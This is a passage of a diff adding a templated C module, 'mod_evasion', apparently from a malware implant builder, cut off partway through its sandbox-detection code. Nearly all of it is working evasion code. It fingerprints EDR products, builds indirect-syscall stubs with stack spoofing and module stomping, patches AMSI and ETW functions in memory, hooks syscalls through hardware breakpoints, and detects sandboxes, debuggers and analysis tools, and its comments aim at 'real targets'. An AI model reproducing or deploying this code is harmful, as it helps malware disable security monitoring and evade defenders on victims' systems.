@@ -1,0 +1,1713 @@
+#include "mod_evasion.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <windows.h>
+#include <tlhelp32.h>
+#include <intrin.h>
+#else
+#include <unistd.h>
+#include <sys/sysinfo.h>
+#include <sys/stat.h>
+#include <stdlib.h>
+#include <time.h>
+#include <dirent.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+
+int mod_evasion_init(void) {
+    return 0;
+}
+
+void mod_evasion_cleanup(void) {
+}
+
+#ifdef _WIN32
+
+{% if mod.adaptive | default(false) %}
+typedef struct {
+    int has_defender;
+    int has_sentinel;
+    int has_crowdstrike;
+    int has_cylance;
+    int has_carbon_black;
+    int edr_count;
+    int security_procs;
+} edr_fingerprint_t;
+
+static edr_fingerprint_t g_fp = {0};
+
+static void fingerprint_edr(void) {
+    struct { const char *dll; int *flag; } checks[] = {
+        {"MpClient.dll",      &g_fp.has_defender},
+        {"SentinelAgent.dll", &g_fp.has_sentinel},
+        {"csagent.dll",       &g_fp.has_crowdstrike},
+        {"CyMemDef64.dll",    &g_fp.has_cylance},
+        {"CbsLite.dll",       &g_fp.has_carbon_black},
+        {NULL, NULL}
+    };
+    for (int i = 0; checks[i].dll; i++) {
+        if (GetModuleHandleA(checks[i].dll)) {
+            *checks[i].flag = 1;
+            g_fp.edr_count++;
+        }
+    }
+
+    static const char *sec_procs[] = {
+        "MsMpEng.exe", "MpCmdRun.exe",
+        "SentinelAgent.exe", "SentinelUI.exe", "SentinelServiceHost.exe",
+        "CSFalconService.exe", "CSFalconContainer.exe",
+        "CylanceSvc.exe",
+        "cb.exe", "RepMgr.exe", "CbDefense.exe",
+        "bdagent.exe", "bdservicehost.exe",
+        "savservice.exe", "SophosAgent.exe",
+        "ccSvcHst.exe", "NortonSecurity.exe",
+        "ekrn.exe", "egui.exe",
+        "kavtray.exe", "avp.exe",
+        NULL
+    };
+
+    HANDLE hSnap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (hSnap != INVALID_HANDLE_VALUE) {
+        PROCESSENTRY32 pe;
+        pe.dwSize = sizeof(pe);
+        if (Process32First(hSnap, &pe)) {
+            do {
+                for (int i = 0; sec_procs[i]; i++) {
+                    if (_stricmp(pe.szExeFile, sec_procs[i]) == 0) {
+                        g_fp.security_procs++;
+                        break;
+                    }
+                }
+            } while (Process32Next(hSnap, &pe));
+        }
+        CloseHandle(hSnap);
+    }
+}
+{% endif %}
+
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+
+/* ── standard stub template (no stack spoof) ── */
+static unsigned char _sc_stub_tpl[] = {
+    0x4C, 0x8B, 0xD1,
+    0xB8, 0x00, 0x00, 0x00, 0x00,
+    0xFF, 0x25, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+
+{% if "stack_spoof" in mod.techniques %}
+/*
+ * Stack-spoof stub layout (72 bytes, allocated in 80-byte slots):
+ *
+ * 0x00  mov r10, rcx
+ * 0x03  mov eax, <SSN>
+ * 0x08  mov [rsp+8], r12          ; save R12 in shadow space
+ * 0x0D  mov [rsp+0x10], rbp       ; save RBP in shadow space
+ * 0x12  mov rbp, <fake_rbp>       ; spoof RBP chain
+ * 0x1C  mov r12, [rsp]            ; R12 = real return addr (survives syscall)
+ * 0x20  lea r11, [rip+0x0A]       ; r11 → trampoline
+ * 0x27  mov [rsp], r11            ; replace return addr with trampoline
+ * 0x2B  jmp [rip+0x0F]            ; indirect syscall via gadget
+ *
+ * trampoline (0x31):
+ * 0x31  mov rbp, [rsp+8]          ; restore RBP from shadow
+ * 0x36  mov r11, r12              ; r11 = real return addr
+ * 0x39  mov r12, [rsp]            ; restore R12 from shadow
+ * 0x3D  jmp r11                   ; return to real caller (RSP correct)
+ *
+ * data (0x40):
+ * 0x40  <gadget pointer>          ; 8 bytes
+ */
+static unsigned char _sc_spoof_tpl[] = {
+    0x4C, 0x8B, 0xD1,
+    0xB8, 0x00, 0x00, 0x00, 0x00,
+    0x4C, 0x89, 0x64, 0x24, 0x08,
+    0x48, 0x89, 0x6C, 0x24, 0x10,
+    0x48, 0xBD, 0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,
+    0x4C, 0x8B, 0x24, 0x24,
+    0x4C, 0x8D, 0x1D, 0x0A, 0x00, 0x00, 0x00,
+    0x4C, 0x89, 0x1C, 0x24,
+    0xFF, 0x25, 0x0F, 0x00, 0x00, 0x00,
+    0x48, 0x8B, 0x6C, 0x24, 0x08,
+    0x4D, 0x8B, 0xDC,
+    0x4C, 0x8B, 0x24, 0x24,
+    0x41, 0xFF, 0xE3,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+#define _SS_OFF_SSN    4
+#define _SS_OFF_RBP    0x14
+#define _SS_OFF_GADGET 0x40
+#define _SS_STUB_SZ    72
+#define _SS_SLOT_SZ    80
+
+static __declspec(align(16)) BYTE _ss_frames[64];
+static void *_ss_frame_ptr = NULL;
+
+static void _ss_init_frames(void) {
+    HMODULE k32   = GetModuleHandleA("kernel32.dll");
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    void *btt = (void *)GetProcAddress(k32,   "BaseThreadInitThunk");
+    void *rus = (void *)GetProcAddress(ntdll, "RtlUserThreadStart");
+    if (!btt || !rus) return;
+
+    ULONG_PTR *f1 = (ULONG_PTR *)(_ss_frames + 32);
+    f1[0] = 0;
+    f1[1] = (ULONG_PTR)rus + 0x21;
+
+    ULONG_PTR *f0 = (ULONG_PTR *)(_ss_frames);
+    f0[0] = (ULONG_PTR)f1;
+    f0[1] = (ULONG_PTR)btt + 0x14;
+
+    _ss_frame_ptr = f0;
+}
+{% endif %}
+
+{% if "module_stomp" in mod.techniques %}
+/* ── module stomping: allocate stubs inside a sacrificial DLL's .text ── */
+static HMODULE _ms_mod   = NULL;
+static BYTE   *_ms_base  = NULL;
+static DWORD   _ms_size  = 0;
+static int     _ms_off   = 0;
+
+static int _ms_init(void) {
+    static const char *victims[] = {
+        /* dbgcore.dll excluded: loading it outside a debugging context is flagged
+           by many EDRs as a strong IOC */
+        "C:\\Windows\\System32\\msftedit.dll",
+        "C:\\Windows\\System32\\xpsservices.dll",
+        "C:\\Windows\\System32\\msls31.dll",
+        NULL
+    };
+    for (int i = 0; victims[i]; i++) {
+        _ms_mod = LoadLibraryA(victims[i]);
+        if (_ms_mod) break;
+    }
+    if (!_ms_mod) return 0;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)_ms_mod;
+    IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS *)((BYTE *)_ms_mod + dos->e_lfanew);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+            _ms_base = (BYTE *)_ms_mod + sec[i].VirtualAddress;
+            _ms_size = sec[i].Misc.VirtualSize;
+            break;
+        }
+    }
+    if (!_ms_base || _ms_size < 0x1000) { _ms_mod = NULL; return 0; }
+
+    DWORD old;
+    VirtualProtect(_ms_base, _ms_size, PAGE_EXECUTE_READWRITE, &old);
+    memset(_ms_base, 0xCC, _ms_size);
+    return 1;
+}
+
+static void *_ms_alloc(int sz) {
+    sz = (sz + 15) & ~15;
+    if (_ms_off + sz > (int)_ms_size) return NULL;
+    void *p = _ms_base + _ms_off;
+    _ms_off += sz;
+    return p;
+}
+
+static void _ms_seal(void) {
+    if (_ms_base) {
+        DWORD old;
+        VirtualProtect(_ms_base, _ms_size, PAGE_EXECUTE_READ, &old);
+    }
+}
+{% endif %}
+
+static void *_sc_page = NULL;
+static int   _sc_next = 0;
+
+{% if "syscall_diversify" in mod.techniques %}
+/* ── syscall diversification: collect all syscall;ret gadgets, pick randomly ── */
+#define _SD_MAX 128
+static void *_sd_gadgets[_SD_MAX];
+static int   _sd_cnt = 0;
+
+static void _sd_collect(void) {
+    HMODULE h = GetModuleHandleA("ntdll.dll");
+    if (!h) return;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)h;
+    IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS *)((BYTE *)h + dos->e_lfanew);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+            BYTE *s = (BYTE *)h + sec[i].VirtualAddress;
+            DWORD sz = sec[i].Misc.VirtualSize;
+            for (DWORD j = 0; j + 2 < sz && _sd_cnt < _SD_MAX; j++) {
+                if (s[j] == 0x0F && s[j+1] == 0x05 && s[j+2] == 0xC3)
+                    _sd_gadgets[_sd_cnt++] = &s[j];
+            }
+        }
+    }
+}
+
+static void *_sd_pick(void) {
+    if (_sd_cnt == 0) return NULL;
+    return _sd_gadgets[(unsigned int)__rdtsc() % _sd_cnt];
+}
+{% else %}
+static void *_sc_gadget = NULL;
+{% endif %}
+
+static void *_sc_find_gadget(void) {
+    HMODULE h = GetModuleHandleA("ntdll.dll");
+    if (!h) return NULL;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER*)h;
+    IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS*)((BYTE*)h + dos->e_lfanew);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+            BYTE *start = (BYTE*)h + sec[i].VirtualAddress;
+            DWORD size  = sec[i].Misc.VirtualSize;
+            for (DWORD j = 0; j + 2 < size; j++) {
+                if (start[j] == 0x0F && start[j+1] == 0x05 && start[j+2] == 0xC3)
+                    return &start[j];
+            }
+        }
+    }
+    return NULL;
+}
+
+static DWORD _sc_resolve_ssn(void *func_addr) {
+    BYTE *p = (BYTE*)func_addr;
+
+    if (p[0] == 0x4C && p[1] == 0x8B && p[2] == 0xD1 && p[3] == 0xB8)
+        return *(DWORD*)(p + 4);
+
+    for (int i = 1; i <= 25; i++) {
+        BYTE *dn = p + (i * 32);
+        if (dn[0] == 0x4C && dn[1] == 0x8B && dn[2] == 0xD1 && dn[3] == 0xB8)
+            return *(DWORD*)(dn + 4) - (DWORD)i;
+        BYTE *up = p - (i * 32);
+        if (up[0] == 0x4C && up[1] == 0x8B && up[2] == 0xD1 && up[3] == 0xB8)
+            return *(DWORD*)(up + 4) + (DWORD)i;
+    }
+    return 0xFFFFFFFF;
+}
+
+static void *_sc_make_stub(const char *nt_func_name) {
+    HMODULE hNtdll = GetModuleHandleA("ntdll.dll");
+    void *func = (void*)GetProcAddress(hNtdll, nt_func_name);
+    if (!func) return NULL;
+
+    DWORD ssn = _sc_resolve_ssn(func);
+    if (ssn == 0xFFFFFFFF) return NULL;
+
+{% if "syscall_diversify" in mod.techniques %}
+    void *gadget = _sd_pick();
+    if (!gadget) gadget = _sc_find_gadget();
+{% else %}
+    if (!_sc_gadget) _sc_gadget = _sc_find_gadget();
+    void *gadget = _sc_gadget;
+{% endif %}
+    if (!gadget) return NULL;
+
+{% if "stack_spoof" in mod.techniques %}
+    BYTE *slot = NULL;
+{% if "module_stomp" in mod.techniques %}
+    if (_ms_base) slot = (BYTE *)_ms_alloc(_SS_SLOT_SZ);
+{% endif %}
+    if (!slot) {
+        if (!_sc_page)
+            _sc_page = VirtualAlloc(NULL, 0x2000, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (!_sc_page || _sc_next + _SS_SLOT_SZ > 0x2000) return NULL;
+        slot = (BYTE *)_sc_page + _sc_next;
+        _sc_next += _SS_SLOT_SZ;
+    }
+    memcpy(slot, _sc_spoof_tpl, _SS_STUB_SZ);
+    *(DWORD *)(slot + _SS_OFF_SSN)    = ssn;
+    *(void **)(slot + _SS_OFF_RBP)    = _ss_frame_ptr;
+    *(void **)(slot + _SS_OFF_GADGET) = gadget;
+{% else %}
+    BYTE *slot = NULL;
+{% if "module_stomp" in mod.techniques %}
+    if (_ms_base) slot = (BYTE *)_ms_alloc(32);
+{% endif %}
+    if (!slot) {
+        if (!_sc_page)
+            _sc_page = VirtualAlloc(NULL, 0x1000, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (!_sc_page || _sc_next + 32 > 0x1000) return NULL;
+        slot = (BYTE *)_sc_page + _sc_next;
+        _sc_next += 32;
+    }
+    memcpy(slot, _sc_stub_tpl, sizeof(_sc_stub_tpl));
+    *(DWORD*)(slot + 4)  = ssn;
+    *(void**)(slot + 14) = gadget;
+{% endif %}
+
+    return slot;
+}
+
+static void _sc_seal(void) {
+{% if "module_stomp" in mod.techniques %}
+    _ms_seal();
+{% endif %}
+    if (_sc_page) {
+        DWORD old;
+{% if "stack_spoof" in mod.techniques %}
+        VirtualProtect(_sc_page, 0x2000, PAGE_EXECUTE_READ, &old);
+{% else %}
+        VirtualProtect(_sc_page, 0x1000, PAGE_EXECUTE_READ, &old);
+{% endif %}
+    }
+}
+
+typedef NTSTATUS (NTAPI *fnNtProtectVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef NTSTATUS (NTAPI *fnNtSetContextThread)(HANDLE, CONTEXT*);
+typedef NTSTATUS (NTAPI *fnNtGetContextThread)(HANDLE, CONTEXT*);
+
+static fnNtProtectVirtualMemory pNtPVM  = NULL;
+static fnNtSetContextThread     pNtSCT  = NULL;
+static fnNtGetContextThread     pNtGCT  = NULL;
+
+static int _sc_init(void) {
+{% if "syscall_diversify" in mod.techniques %}
+    _sd_collect();
+{% endif %}
+{% if "module_stomp" in mod.techniques %}
+    _ms_init();
+{% endif %}
+{% if "stack_spoof" in mod.techniques %}
+    _ss_init_frames();
+{% endif %}
+    pNtPVM = (fnNtProtectVirtualMemory)_sc_make_stub("NtProtectVirtualMemory");
+    pNtSCT = (fnNtSetContextThread)_sc_make_stub("NtSetContextThread");
+    pNtGCT = (fnNtGetContextThread)_sc_make_stub("NtGetContextThread");
+    _sc_seal();
+    return (pNtPVM && pNtSCT && pNtGCT) ? 1 : 0;
+}
+
+static BOOL _sc_VirtualProtect(LPVOID addr, SIZE_T size, DWORD prot, PDWORD old) {
+    PVOID base = addr;
+    SIZE_T sz  = size;
+    return (pNtPVM((HANDLE)-1, &base, &sz, prot, old) >= 0);
+}
+
+#endif
+{% endif %}
+
+{% if "amsi_patch" in mod.techniques %}
+static int patch_amsi_direct(void) {
+    HMODULE hAmsi = LoadLibraryA("amsi.dll");
+    if (!hAmsi) return -1;
+    FARPROC p = GetProcAddress(hAmsi, "AmsiScanBuffer");
+    if (!p) return -1;
+#ifdef _WIN64
+    unsigned char patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
+#else
+    unsigned char patch[] = { 0x31, 0xC0, 0xC2, 0x18, 0x00 };
+#endif
+    DWORD old;
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    memcpy(p, patch, sizeof(patch));
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), old, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), old, &old);
+    return 0;
+}
+{% endif %}
+
+{% if "etw_patch" in mod.techniques %}
+static int patch_etw_eventwrite(void) {
+    FARPROC p = GetProcAddress(GetModuleHandleA("ntdll.dll"), "EtwEventWrite");
+    if (!p) return -1;
+#ifdef _WIN64
+    unsigned char patch[] = { 0x33, 0xC0, 0xC3 };
+#else
+    unsigned char patch[] = { 0x33, 0xC0, 0xC2, 0x14, 0x00 };
+#endif
+    DWORD old;
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    memcpy(p, patch, sizeof(patch));
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), old, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), old, &old);
+    return 0;
+}
+
+static int patch_etw_nttrace(void) {
+    FARPROC p = GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtTraceEvent");
+    if (!p) return -1;
+#ifdef _WIN64
+    unsigned char patch[] = { 0x33, 0xC0, 0xC3 };
+#else
+    unsigned char patch[] = { 0x33, 0xC0, 0xC2, 0x10, 0x00 };
+#endif
+    DWORD old;
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), PAGE_EXECUTE_READWRITE, &old);
+    memcpy(p, patch, sizeof(patch));
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    if (pNtPVM)
+        _sc_VirtualProtect((LPVOID)p, sizeof(patch), old, &old);
+    else
+#endif
+{% endif %}
+    VirtualProtect(p, sizeof(patch), old, &old);
+    return 0;
+}
+{% endif %}
+
+{% if "amsi_patch" in mod.techniques or "etw_patch" in mod.techniques %}
+#ifdef _WIN64
+
+static void *_hwbp_amsi_addr = NULL;
+static void *_hwbp_etw_addr  = NULL;
+static PVOID _hwbp_veh       = NULL;
+static int _hwbp_amsi_ok     = 0;
+static int _hwbp_etw_ok      = 0;
+
+static LONG CALLBACK _hwbp_handler(PEXCEPTION_POINTERS ex) {
+    if (ex->ExceptionRecord->ExceptionCode != STATUS_SINGLE_STEP)
+        return EXCEPTION_CONTINUE_SEARCH;
+
+    PCONTEXT ctx = ex->ContextRecord;
+    void *fault  = (void*)ctx->Rip;
+
+{% if "amsi_patch" in mod.techniques %}
+
+    if (fault == _hwbp_amsi_addr) {
+
+        void **pResult = (void**)(ctx->Rsp + 0x30);
+        if (pResult && *pResult)
+            *(DWORD*)(*pResult) = 0; 
+        ctx->Rax = 0x80070057; 
+        ctx->Rip = *(DWORD64*)ctx->Rsp; 
+        ctx->Rsp += 8;
+        return EXCEPTION_CONTINUE_EXECUTION;
+    }
+{% endif %}
+
+{% if "etw_patch" in mod.techniques %}
+
+    if (fault == _hwbp_etw_addr) {
+        ctx->Rax = 0; 
+        ctx->Rip = *(DWORD64*)ctx->Rsp;
+        ctx->Rsp += 8;
+        return EXCEPTION_CONTINUE_EXECUTION;
+    }
+{% endif %}
+
+    return EXCEPTION_CONTINUE_SEARCH;
+}
+
+static int _hwbp_set(HANDLE hThread, int drIndex, void *addr) {
+    CONTEXT ctx;
+    ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+
+{% if "indirect_syscalls" in mod.techniques %}
+    if (pNtGCT) {
+        pNtGCT(hThread, &ctx);
+    } else {
+        GetThreadContext(hThread, &ctx);
+    }
+{% else %}
+    GetThreadContext(hThread, &ctx);
+{% endif %}
+
+    switch (drIndex) {
+        case 0: ctx.Dr0 = (DWORD64)addr; break;
+        case 1: ctx.Dr1 = (DWORD64)addr; break;
+        case 2: ctx.Dr2 = (DWORD64)addr; break;
+        case 3: ctx.Dr3 = (DWORD64)addr; break;
+    }
+
+    ctx.Dr7 &= ~(3ULL << (drIndex * 2));       
+    ctx.Dr7 |= (1ULL << (drIndex * 2));         
+
+    ctx.Dr7 &= ~(0xFULL << (16 + drIndex * 4));
+
+    ctx.Dr6 = 0; 
+
+{% if "indirect_syscalls" in mod.techniques %}
+    if (pNtSCT) {
+        pNtSCT(hThread, &ctx);
+    } else {
+        SetThreadContext(hThread, &ctx);
+    }
+{% else %}
+    SetThreadContext(hThread, &ctx);
+{% endif %}
+
+    return 1;
+}
+
+static void _hwbp_install_all_threads(void) {
+    DWORD pid = GetCurrentProcessId();
+    DWORD tid = GetCurrentThreadId();
+
+    if (!_hwbp_veh)
+        _hwbp_veh = AddVectoredExceptionHandler(1, _hwbp_handler);
+
+{% if "amsi_patch" in mod.techniques %}
+    {
+        HMODULE hAmsi = LoadLibraryA("amsi.dll");
+        if (hAmsi)
+            _hwbp_amsi_addr = (void*)GetProcAddress(hAmsi, "AmsiScanBuffer");
+    }
+{% endif %}
+
+{% if "etw_patch" in mod.techniques %}
+    {
+        HMODULE hNtdll = GetModuleHandleA("ntdll.dll");
+        if (hNtdll)
+            _hwbp_etw_addr = (void*)GetProcAddress(hNtdll, "NtTraceEvent");
+    }
+{% endif %}
+
+{% if "amsi_patch" in mod.techniques %}
+    _hwbp_amsi_ok = (_hwbp_amsi_addr != NULL);
+{% endif %}
+{% if "etw_patch" in mod.techniques %}
+    _hwbp_etw_ok = (_hwbp_etw_addr != NULL);
+{% endif %}
+
+    HANDLE hSnap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (hSnap == INVALID_HANDLE_VALUE) return;
+
+    THREADENTRY32 te;
+    te.dwSize = sizeof(te);
+    if (Thread32First(hSnap, &te)) {
+        do {
+            if (te.th32OwnerProcessID != pid) continue;
+            HANDLE hThread;
+            if (te.th32ThreadID == tid) {
+                hThread = GetCurrentThread();
+            } else {
+                hThread = OpenThread(THREAD_SET_CONTEXT | THREAD_GET_CONTEXT |
+                                     THREAD_SUSPEND_RESUME, FALSE, te.th32ThreadID);
+                if (!hThread) continue;
+                SuspendThread(hThread);
+            }
+
+            int dr = 0;
+{% if "amsi_patch" in mod.techniques %}
+            if (_hwbp_amsi_addr) _hwbp_set(hThread, dr++, _hwbp_amsi_addr);
+{% endif %}
+{% if "etw_patch" in mod.techniques %}
+            if (_hwbp_etw_addr) _hwbp_set(hThread, dr++, _hwbp_etw_addr);
+{% endif %}
+
+            if (te.th32ThreadID != tid) {
+                ResumeThread(hThread);
+                CloseHandle(hThread);
+            }
+        } while (Thread32Next(hSnap, &te));
+    }
+    CloseHandle(hSnap);
+}
+
+#endif
+{% endif %}
+
+{% if "hwbp_syscalls" in mod.techniques %}
+#ifdef _WIN64
+
+/*
+ * Hardware-breakpoint syscalls.
+ *
+ * Dr registers point at the first byte of a few ntdll Nt* functions. When the
+ * implant calls one of them, the instruction breakpoint fires before the body
+ * runs. The VEH handler writes the service number into RAX and points RIP at
+ * ntdll's own `syscall` instruction, so the call becomes a direct syscall from
+ * inside ntdll: userland hooks are never executed and not one byte of ntdll is
+ * patched. Four slots exist; slots already used by the AMSI/ETW breakpoints
+ * are skipped.
+ */
+
+#define HSYS_SLOTS 4
+
+static void   *_hsys_fn[HSYS_SLOTS];
+static DWORD   _hsys_num[HSYS_SLOTS];
+static int     _hsys_count = 0;
+static int     _hsys_next  = {% if "amsi_patch" in mod.techniques and "etw_patch" in mod.techniques %}2{% elif "amsi_patch" in mod.techniques or "etw_patch" in mod.techniques %}1{% else %}0{% endif %};
+static PVOID   _hsys_veh   = NULL;
+static BYTE   *_hsys_syscall = NULL;
+
+static BYTE *_hsys_find_syscall(void) {
+    HMODULE h = GetModuleHandleA("ntdll.dll");
+    if (!h) return NULL;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER*)h;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS*)((BYTE*)h + dos->e_lfanew);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (!(sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
+        BYTE *s = (BYTE*)h + sec[i].VirtualAddress;
+        SIZE_T n = sec[i].Misc.VirtualSize;
+        for (SIZE_T k = 0; k + 3 < n; k++) {
+            if (s[k] == 0x0F && s[k + 1] == 0x05 && s[k + 2] == 0xC3)
+                return s + k;
+        }
+    }
+    return NULL;
+}
+
+/* Read the service number from the live stub, past a possible trampoline. */
+static DWORD _hsys_ssn(void *fn) {
+    BYTE *p = (BYTE*)fn;
+    for (int i = 0; i < 24; i++) {
+        if (p[i] == 0x4C && p[i + 1] == 0x8B && p[i + 2] == 0xD1 && p[i + 3] == 0xB8)
+            return *(DWORD*)(p + i + 4);
+    }
+    return 0;
+}
+
+static LONG CALLBACK _hsys_handler(PEXCEPTION_POINTERS ex) {
+    if (ex->ExceptionRecord->ExceptionCode != STATUS_SINGLE_STEP)
+        return EXCEPTION_CONTINUE_SEARCH;
+    PCONTEXT c = ex->ContextRecord;
+    for (int i = 0; i < _hsys_count; i++) {
+        if ((void*)c->Rip != _hsys_fn[i]) continue;
+        c->Rax = (DWORD64)_hsys_num[i];
+        c->Rip = (DWORD64)_hsys_syscall;
+        c->EFlags |= 0x10000; /* RF: do not trap again straight away */
+        return EXCEPTION_CONTINUE_EXECUTION;
+    }
+    return EXCEPTION_CONTINUE_SEARCH;
+}
+
+static void _hsys_apply_dr(void) {
+    CONTEXT c;
+    DWORD64 f[4];
+    memset(&c, 0, sizeof(c));
+    c.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    if (!GetThreadContext(GetCurrentThread(), &c)) return;
+    f[0] = c.Dr0; f[1] = c.Dr1; f[2] = c.Dr2; f[3] = c.Dr3;
+    for (int i = 0; i < _hsys_count; i++)
+        f[_hsys_next + i] = (DWORD64)_hsys_fn[i];
+    c.Dr0 = f[0]; c.Dr1 = f[1]; c.Dr2 = f[2]; c.Dr3 = f[3];
+    for (int i = 0; i < _hsys_count; i++) {
+        int s = _hsys_next + i;
+        c.Dr7 |= (1ULL << (s * 2));         /* local enable */
+        c.Dr7 &= ~(3ULL << (s * 2 + 16));   /* break on execute */
+        c.Dr7 &= ~(2ULL << (s * 2 + 16));   /* length 1 byte */
+    }
+    SetThreadContext(GetCurrentThread(), &c);
+}
+
+static void hwbp_syscalls_init(void) {
+    static const char *names[] = {
+        "NtAllocateVirtualMemory", "NtProtectVirtualMemory",
+        "NtWriteVirtualMemory",    "NtCreateThreadEx",
+    };
+    HMODULE h;
+
+    if (_hsys_count) { _hsys_apply_dr(); return; }
+    _hsys_syscall = _hsys_find_syscall();
+    if (!_hsys_syscall) return;
+    h = GetModuleHandleA("ntdll.dll");
+    if (!h) return;
+
+    for (int i = 0; i < 4 && (_hsys_next + _hsys_count) < HSYS_SLOTS; i++) {
+        void *fn = (void*)GetProcAddress(h, names[i]);
+        DWORD ssn;
+        if (!fn) continue;
+        ssn = _hsys_ssn(fn);
+        if (!ssn) continue;
+        _hsys_fn[_hsys_count] = fn;
+        _hsys_num[_hsys_count] = ssn;
+        _hsys_count++;
+    }
+    if (!_hsys_count) return;
+    if (!_hsys_veh)
+        _hsys_veh = AddVectoredExceptionHandler(1, _hsys_handler);
+    _hsys_apply_dr();
+}
+
+#endif
+{% endif %}
+
+{% if "sandbox_detect" in mod.techniques or mod.techniques is not defined %}
+static int detect_sandbox(void) {
+    SYSTEM_INFO si;
+    GetSystemInfo(&si);
+    if (si.dwNumberOfProcessors < {{ mod.min_cpus | default(2) }}) return 1;
+
+    MEMORYSTATUSEX mem = { .dwLength = sizeof(mem) };
+    GlobalMemoryStatusEx(&mem);
+    if (mem.ullTotalPhys < ({{ mod.min_ram_gb | default(4) }}ULL * 1024 * 1024 * 1024)) return 1;
+
+    if (GetTickCount64() < {{ mod.min_uptime_ms | default(600000) }}) return 1;
+
+    if (IsDebuggerPresent()) return 1;
+
+    typedef NTSTATUS(WINAPI *pNtQIP)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+    pNtQIP NtQIP = (pNtQIP)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtQueryInformationProcess");
+    if (NtQIP) {
+        DWORD debugPort = 0;
+        NtQIP(GetCurrentProcess(), 7, &debugPort, sizeof(debugPort), NULL);
+        if (debugPort) return 1;
+    }
+
+    int cpuinfo[4];
+    __cpuid(cpuinfo, 1);
+    if (cpuinfo[2] & (1 << 31)) {
+        __cpuid(cpuinfo, 0x40000000);
+        char brand[13] = {0};
+        memcpy(brand, &cpuinfo[1], 12);
+        if (strstr(brand, "VBoxVBox") || strstr(brand, "VMwareVMware"))
+            return 1;
+    }
+
+    static const char *sandbox_dlls[] = {
+        "sbiedll.dll", "api_log.dll",
+        "dir_watch.dll", "pstorec.dll", "vmcheck.dll", "wpespy.dll", NULL
+        /* dbghelp.dll intentionally excluded: legitimately loaded by VS, crash reporters,
+           etc. — would cause false-positive exits on real targets */
+    };
+    for (int i = 0; sandbox_dlls[i]; i++)
+        if (GetModuleHandleA(sandbox_dlls[i])) return 1;
+
+    static const char *analysis_windows[] = {
+        "x32dbg", "x64dbg", "OllyDbg", "IDA", "Ghidra",
+        "Process Monitor", "Wireshark", "Fiddler", NULL
+    };
+    for (int i = 0; analysis_windows[i]; i++)
+        if (FindWindowA(NULL, analysis_windows[i])) return 1;
+
+    char user[256], comp[256];
+    DWORD sz = sizeof(user);
+    GetUserNameA(user, &sz);
+    sz = sizeof(comp);
+    GetComputerNameA(comp, &sz);
+    _strlwr(user); _strlwr(comp);
+
+    static const char *suspicious[] = {
+        "sandbox", "malware", "virus", "sample", "test",
+        "analysis", "cuckoo", "joe", "anubis", NULL
+    };
